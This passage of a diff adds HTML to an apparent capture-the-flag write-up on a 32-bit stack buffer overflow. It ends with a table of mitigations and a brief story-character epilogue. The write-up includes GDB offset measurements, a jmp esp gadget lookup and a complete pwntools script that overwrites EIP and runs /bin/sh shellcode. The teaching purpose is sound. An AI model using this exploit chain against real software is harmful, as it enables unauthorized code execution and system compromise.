+-5-4-11-12-44.7-59.3-101.3-106.3-170-141s-145.3-54.3-229-60H0V214z"/></svg></span><span class="brace-right" style="height:0.548em;"><svg xmlns="http://www.w3.org/2000/svg" width="400em" height="0.548em" viewBox="0 0 400000 548" preserveAspectRatio="xMaxYMin slice"><path d="M399994 0l6 6v35l-6 11c-56 104-135.3 181.3-238 232-57.3
+ 28.7-117 45-179 50H-300V214h399897c43.3-7 81-15 113-26 100.7-33 179.7-91 237
+-174 2.7-5 6-9 10-13 .7-1 7.3-1 20-1h17z"/></svg></span></span></span><span style="top:-3em;"><span class="pstrut" style="height:3em;"></span><span class="mord"><span class="mord text"><span class="mord">new EIP</span></span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.648em;"><span></span></span></span></span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:1.4702em;"><span></span></span></span></span></span><span class="mspace" style="margin-right:0.2222em;"></span><span class="mbin">+</span><span class="mspace" style="margin-right:0.2222em;"></span></span><span class="katex-base"><span class="katex-strut" style="height:0.8889em;vertical-align:-0.1944em;"></span><span class="mord text"><span class="mord">next-stage data</span></span></span></span></span></span>
+<p>Bytes <code>0..139</code> are padding. Bytes <code>140..143</code> replace the saved EIP.</p>
+
+<h3 class="relative group">Relate ESP to the payload
+    <div id="relate-esp-to-the-payload" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#relate-esp-to-the-payload" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The same GDB snapshot records <code>ESP = 0xffba8bb0</code>. ESP itself is a runtime stack address and changes with ASLR, so applying <code>cyclic_find()</code> directly to that address would be meaningless. The useful evidence is the first cyclic word stored <em>at</em> ESP:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>esp  0xffba8bb0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>0xffba8bb0: 0x6261616c  0x6261616d  0x6261616e  0x6261616f</span></span></code></pre></div></div>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>cyclic_find(<span style="color:#ae81ff">0x6261616c</span>)</span></span></code></pre></div></div>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>144</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The first cyclic word at ESP corresponds to offset 144."
+    src="/images/buffer-overflow-8.png"
+    ></figure>
+</p>
+<p>Offset 144 is four bytes after the saved EIP offset. This is the layout expected after <code>ret</code>: EIP has consumed bytes <code>140..143</code>, while ESP points to the bytes immediately following them. If EIP can be redirected to a <code>jmp esp</code> instruction, execution will continue at our next-stage data.</p>
+
+<h3 class="relative group">Find a stable <code>jmp esp</code> gadget
+    <div id="find-a-stable-jmp-esp-gadget" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#find-a-stable-jmp-esp-gadget" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The challenge points to <code>func_trampoline</code>. Looking up the symbol gives the function entry:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>elf <span style="color:#f92672">=</span> ELF(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>print(hex(elf<span style="color:#f92672">.</span>symbols[<span style="color:#e6db74">&#39;func_trampoline&#39;</span>]))</span></span></code></pre></div></div>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>0x8049213</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The ELF symbol table locates func_trampoline at 0x08049213."
+    src="/images/buffer-overflow-10.png"
+    ></figure>
+</p>
+<p>The function address is not yet the answer. It marks the beginning of the function, while the exploit needs the address of the actual <code>jmp esp</code> instruction. Disassembly resolves the distinction:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>elf <span style="color:#f92672">=</span> ELF(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>address <span style="color:#f92672">=</span> elf<span style="color:#f92672">.</span>symbols[<span style="color:#e6db74">&#39;func_trampoline&#39;</span>]
+</span></span><span style="display:flex;"><span>print(elf<span style="color:#f92672">.</span>disasm(address, <span style="color:#ae81ff">16</span>))</span></span></code></pre></div></div>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>08049213: 55             push ebp
+</span></span><span style="display:flex;"><span>08049214: 89 e5          mov  ebp, esp
+</span></span><span style="display:flex;"><span>08049216: e8 a2 03 00 00 call 0x80495bd
+</span></span><span style="display:flex;"><span>0804921b: 05 e5 2d 00 00 add  eax, 0x2de5
+</span></span><span style="display:flex;"><span>08049220: ff e4          jmp  esp</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Disassembly identifies the actual jmp esp instruction at 0x08049220."
+    src="/images/buffer-overflow-11.png"
+    ></figure>
+</p>
+<p>The correct gadget is <code>0x08049220</code>, not the symbol entry <code>0x08049213</code>. Jumping to the function entry would execute a prologue and call before reaching the gadget, changing the stack along the way. Jumping directly to <code>0x08049220</code> preserves the ESP relationship measured in GDB.</p>
+<p>Because the binary is non-PIE, <code>0x08049220</code> remains stable between executions. The stack address may vary, but the gadget converts the known code address into a jump to the current ESP value.</p>
+
+<h3 class="relative group">Craft the final payload
+    <div id="craft-the-final-payload" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#craft-the-final-payload" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The final payload combines the measured offset, the packed gadget address, and i386 shellcode:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>context<span style="color:#f92672">.</span>arch <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;i386&#39;</span>
+</span></span><span style="display:flex;"><span>p <span style="color:#f92672">=</span> process(<span style="color:#e6db74">&#39;/opt/target_binary&#39;</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;42&#39;</span>)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;2&#39;</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>payload <span style="color:#f92672">=</span> (
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">140</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">+</span> p32(<span style="color:#ae81ff">0x08049220</span>)
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">+</span> asm(shellcraft<span style="color:#f92672">.</span>sh())
+</span></span><span style="display:flex;"><span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>sendline(payload)
+</span></span><span style="display:flex;"><span>p<span style="color:#f92672">.</span>interactive()</span></span></code></pre></div></div>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The final exploit combines 140 bytes of padding, the gadget, and shellcode."
+    src="/images/buffer-overflow-12.png"
+    ></figure>
+</p>
+<p>The execution sequence is now fully accounted for:</p>
+<ol>
+<li><code>b'A' * 140</code> fills the local buffer and intervening stack data up to the saved return address.</li>
+<li><code>p32(0x08049220)</code> writes the gadget in little-endian order as <code>20 92 04 08</code>.</li>
+<li><code>ret</code> pops that value into EIP.</li>
+<li><code>jmp esp</code> transfers execution to the next byte on the stack.</li>
+<li>The next byte is the beginning of <code>asm(shellcraft.sh())</code>.</li>
+<li>The shellcode invokes <code>/bin/sh</code>.</li>
+<li><code>p.interactive()</code> keeps standard input and output attached to the shell.</li>
+</ol>
 
 <h3 class="relative group">Final result
     <div id="final-result" class="anchor"></div>
@@ -921,6 +1336,17 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
     </span>
     
 </h3>
+<p>The platform opened an interactive shell and displayed <strong>Shell Access Granted</strong>. It then marked every learning step complete.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The exploit reaches an interactive shell and the platform records 9/9 steps."
+    src="/images/buffer-overflow-13.png"
+    ></figure>
+</p>
+<p>The successful shell verifies more than a controlled crash. It demonstrates the complete control-flow chain: saved EIP overwrite, stable gadget execution, transfer to ESP, and execution of attacker-supplied machine code.</p>
 
 <h2 class="relative group">NPC closing words
     <div id="npc-closing-words" class="anchor"></div>
@@ -931,8 +1357,59 @@ It’ll coach you through it. I’m just here for moral support and, apparently,
     </span>
     
 </h2>
-<blockquote><p>Insert the NPC&rsquo;s closing dialogue after completing the challenge.</p>
+<blockquote><p>Shell! Totally tubular. I poked around while you celebrated. There&rsquo;s a status line in its logs:</p>
+<p>BLOCK 4,812 VERIFIED // FABRICATION ARRAY: STANDBY // GUIDANCE BUS: OFFLINE // AUTHORIZATION: PENDING</p>
+<p>Fabrication. Guidance. That&rsquo;s a lot of machine for a pyramid, dude. It&rsquo;s all waiting on one sign-off.</p>
+<p>Still waiting on authorization. Whoever holds that button&hellip; I kinda don&rsquo;t want them to press it. Stay curious, surfer.</p>
 </blockquote>
+<h2 class="relative group">Defensive perspective
+    <div id="defensive-perspective" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#defensive-perspective" aria-label="Anchor">#</a>
+    </span>
+    
+</h2>
+<p>The exploit depends on several conditions being true at the same time. Removing any one of them changes or breaks the demonstrated chain:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Weakness or missing mitigation</th>
+					<th>Role in the exploit</th>
+					<th>Defensive measure</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Unbounded <code>strcpy()</code></td>
+					<td>Writes beyond the 128-byte destination</td>
+					<td>Enforce destination length; use a bounded design and validate input size</td>
+			</tr>
+			<tr>
+					<td>No stack canary</td>
+					<td>Allows the corrupted frame to reach <code>ret</code></td>
+					<td>Compile with stack-protector support</td>
+			</tr>
+			<tr>
+					<td>Non-PIE executable</td>
+					<td>Keeps <code>0x08049220</code> stable</td>
+					<td>Build as PIE and use ASLR</td>
+			</tr>
+			<tr>
+					<td>Executable stack</td>
+					<td>Allows injected shellcode to run</td>
+					<td>Mark the stack non-executable with NX/DEP</td>
+			</tr>
+			<tr>
+					<td>Reusable indirect branch</td>
+					<td>Redirects execution to attacker-controlled stack data</td>
+					<td>Apply control-flow protection and reduce useful gadgets</td>
+			</tr>
+	</tbody>
+</table>
+<p>The useful lesson is not simply that 200 <code>A</code> bytes crash a process. It is the progression from observation to control. A defensible exploit writeup should show where each important value came from, what it proves, and which assumption the next step relies on.</p>
+
           
           
           
